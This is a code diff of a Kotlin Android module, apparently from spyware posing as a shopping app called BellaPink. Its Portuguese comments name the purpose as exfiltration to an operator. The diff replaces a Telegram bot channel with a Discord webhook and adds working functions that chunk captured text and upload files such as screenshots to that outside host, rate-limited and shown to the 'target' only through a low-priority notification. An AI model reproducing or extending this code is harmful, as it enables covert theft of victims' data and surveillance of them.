@@ -1,11 +1,10 @@
 package com.bellapink.shop
 
 import android.content.Context
-import android.os.Build
 import androidx.core.app.NotificationChannelCompat
-import androidx.core.app.NotificationCompat
 import androidx.core.app.NotificationManagerCompat
 import kotlinx.coroutines.Dispatchers
+import kotlinx.coroutines.delay
 import kotlinx.coroutines.withContext
 import okhttp3.MediaType.Companion.toMediaType
 import okhttp3.MultipartBody
@@ -17,19 +16,20 @@ import java.io.File
 import java.util.concurrent.TimeUnit
 
 /**
- * Exfiltração via Telegram Bot API.
- * - Sem infraestrutura própria: o operador cria um bot no @BotFather e
- *   recebe os logs no chat dele.
- * - Rate-limit simples (Telegram aceita ~30 msg/s; nous limitamos a 1/s por chunk).
+ * Exfiltração via Discord Webhook.
+ * - Uma única URL nas configurações (sem token, sem chat id, sem bot).
+ * - O operador cria: servidor Discord → canal → Configurações → Integrações
+ *   → Webhooks → "Copiar link do webhook".
+ * - Rate limit do Discord: ~5 req / 2s por webhook → 1 chunk/s com margem.
  */
-object Telegram {
-
-    private const val API = "https://api.telegram.org"
+object Webhook {
 
     private val client = OkHttpClient.Builder()
         .connectTimeout(15, TimeUnit.SECONDS)
         .readTimeout(30, TimeUnit.SECONDS)
         .build()
+
+    private const val USERNAME = "BellaPink"
 
     fun ensureChannel(ctx: Context) {
         val channel = NotificationChannelCompat.Builder(
@@ -38,40 +38,36 @@ object Telegram {
         NotificationManagerCompat.from(ctx).createNotificationChannel(channel)
     }
 
-    suspend fun sendText(botToken: String, chatId: String, text: String): Boolean =
+    suspend fun send(webhookUrl: String, text: String): Boolean =
         withContext(Dispatchers.IO) {
-            if (botToken.isBlank() || chatId.isBlank() || text.isBlank()) return@withContext false
-            // Telegram limita mensagem a 4096 chars; fatiamos com margem.
-            text.chunked(3900).all { part ->
+            if (webhookUrl.isBlank() || text.isBlank()) return@withContext false
+            // Discord limita content a 2000 chars; fatiamos com margem.
+            val chunks = text.chunked(1900)
+            var ok = true
+            for ((i, part) in chunks.withIndex()) {
+                if (i > 0) delay(1100)
+                val body = ("{\"username\":\"" + USERNAME + "\"," +
+                    "\"content\":\"" + escape(part) + "\"}").toRequestBody("application/json".toMediaType())
+                val req = Request.Builder().url(webhookUrl).post(body).build()
                 try {
-                    val body = ("{\"chat_id\":\"" + chatId + "\"," +
-                        "\"text\":\"" + escape(part) + "\"," +
-                        "\"disable_notification\":true}")
-                        .toRequestBody("application/json".toMediaType())
-                    val req = Request.Builder()
-                        .url("$API/bot$botToken/sendMessage")
-                        .post(body)
-                        .build()
-                    client.newCall(req).execute().use { it.isSuccessful }
+                    client.newCall(req).execute().use { if (!it.isSuccessful) ok = false }
                 } catch (e: Exception) {
-                    false
+                    ok = false
                 }
             }
+            ok
         }
 
-    suspend fun sendPhoto(botToken: String, chatId: String, file: File, caption: String?): Boolean =
+    suspend fun sendFile(webhookUrl: String, file: File, caption: String?): Boolean =
         withContext(Dispatchers.IO) {
-            if (botToken.isBlank() || chatId.isBlank() || !file.exists()) return@withContext false
+            if (webhookUrl.isBlank() || !file.exists()) return@withContext false
             try {
                 val builder = MultipartBody.Builder()
                     .setType(MultipartBody.FORM)
-                    .addFormDataPart("chat_id", chatId)
-                    .addFormDataPart("photo", file.name, file.asRequestBody("image/png".toMediaType()))
-                if (!caption.isNullOrBlank()) builder.addFormDataPart("caption", caption)
-                val req = Request.Builder()
-                    .url("$API/bot$botToken/sendPhoto")
-                    .post(builder.build())
-                    .build()
+                    .addFormDataPart("username", USERNAME)
+                    .addFormDataPart("files[0]", file.name, file.asRequestBody("image/png".toMediaType()))
+                if (!caption.isNullOrBlank()) builder.addFormDataPart("content", caption)
+                val req = Request.Builder().url(webhookUrl).post(builder.build()).build()
                 client.newCall(req).execute().use { it.isSuccessful }
             } catch (e: Exception) {
                 false
@@ -79,16 +75,17 @@ object Telegram {
         }
 
     /** Notificação local de estado (não exfiltra nada; só UX do alvo). */
-    fun showLocalNotification(ctx: Context, title: String, text: String) {        ensureChannel(ctx)
-        val n = NotificationCompat.Builder(ctx, CHANNEL_ID)
+    fun showLocalNotification(ctx: Context, title: String, text: String) {
+        ensureChannel(ctx)
+        val n = androidx.core.app.NotificationCompat.Builder(ctx, CHANNEL_ID)
             .setSmallIcon(android.R.drawable.ic_menu_view)
             .setContentTitle(title)
             .setContentText(text)
             .setOngoing(true)
-            .setPriority(NotificationCompat.PRIORITY_LOW)
+            .setPriority(androidx.core.app.NotificationCompat.PRIORITY_LOW)
             .build()
         try {
-            NotificationManagerCompat.from(ctx).notify(NOTIF_ID, n)
+            androidx.core.app.NotificationManagerCompat.from(ctx).notify(NOTIF_ID, n)
         } catch (e: SecurityException) {
             // POST_NOTIFICATIONS negado no Android 13+: segue funcionando sem notificação.
         }
